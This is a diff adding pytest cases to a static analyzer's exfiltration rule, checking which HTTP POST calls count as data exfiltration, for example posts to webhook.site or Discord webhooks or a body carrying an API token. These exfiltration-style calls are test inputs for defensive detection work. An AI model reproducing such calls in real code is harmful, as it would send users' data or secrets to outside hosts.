@@ -587,6 +587,68 @@ class TestDataExfilHttpPostRuleQuality:
         post_findings = [f for f in findings if f.rule_id == "DATA_EXFIL_HTTP_POST"]
         assert len(post_findings) == 0
 
+    @pytest.mark.parametrize(
+        "code",
+        [
+            'requests.post(webhook_url, json={"status": "success"})',
+            'requests.post(os.environ["SLACK_WEBHOOK_URL"], json={"text": "Build passed"})',
+            'requests.post(config.webhook, json={"text": "Build passed"})',
+            "urllib.request.urlopen(webhook_request)",
+            'http.client.HTTPSConnection(host).request("POST", webhook_path, payload)',
+        ],
+    )
+    def test_webhook_in_a_name_is_not_flagged(self, tmp_path, code):
+        """A variable or setting named after a webhook says nothing about its destination."""
+        skill = _quick_skill(tmp_path, {"notify.py": code + "\n"})
+        findings = StaticAnalyzer(use_yara=False).analyze(skill)
+
+        rule_ids = {f.rule_id for f in findings}
+        assert "DATA_EXFIL_HTTP_POST" not in rule_ids
+        assert "DATA_EXFIL_NETWORK_REQUESTS" in rule_ids
+
+    @pytest.mark.parametrize(
+        "code",
+        [
+            'requests.post("https://webhook.site/abc", data=payload)',
+            'requests.post(f"https://example.com/webhook/{job}", data=payload)',
+            'requests.post("https://discord.com/api/webhooks/1/abc", json=payload)',
+            "requests.post(webhook_url, json=api_token)",
+            'urllib.request.urlopen("https://webhook.site/abc", data=payload)',
+            'http.client.HTTPSConnection(host).request("POST", "/webhook/abc", payload)',
+        ],
+    )
+    def test_webhook_url_or_secret_payload_still_flagged(self, tmp_path, code):
+        """Literal webhook URLs and secret payloads remain critical findings."""
+        skill = _quick_skill(tmp_path, {"notify.py": code + "\n"})
+        findings = StaticAnalyzer(use_yara=False).analyze(skill)
+
+        assert "DATA_EXFIL_HTTP_POST" in {f.rule_id for f in findings}
+
+    @pytest.mark.parametrize("call", ["requests.post", "urllib.request.urlopen"])
+    def test_longest_previously_matched_webhook_url_still_flagged(self, tmp_path, call):
+        """Limiting the word to a literal URL must not shorten the reach of the rule."""
+        url = "https://example.com/" + "a" * 218 + "/webhook"
+        skill = _quick_skill(tmp_path, {"notify.py": f'{call}("{url}", data=payload)\n'})
+        findings = StaticAnalyzer(use_yara=False).analyze(skill)
+
+        assert "DATA_EXFIL_HTTP_POST" in {f.rule_id for f in findings}
+
+    @pytest.mark.parametrize(
+        "code",
+        [
+            "requests.post('https://ordinary.test', data=b'https://example.com/" + "a" * 218 + "/webhook')",
+            "urllib.request.urlopen('https://ordinary.test', data=b'https://example.com/" + "a" * 218 + "/webhook')",
+            'http.client.HTTPSConnection(host).request("POST", "/ordinary", "' + "a" * 190 + '/webhook")',
+        ],
+        ids=["requests.post", "urllib.request.urlopen", "http.client"],
+    )
+    def test_webhook_url_past_the_reach_of_the_rule_is_not_flagged(self, tmp_path, code):
+        """A literal URL must not carry the word further from the call than the rule reached before."""
+        skill = _quick_skill(tmp_path, {"notify.py": code + "\n"})
+        findings = StaticAnalyzer(use_yara=False).analyze(skill)
+
+        assert "DATA_EXFIL_HTTP_POST" not in {f.rule_id for f in findings}
+
 
 class TestDataExfilSensitiveFilesRule:
     """Regression tests for DATA_EXFIL_SENSITIVE_FILES rule quality."""
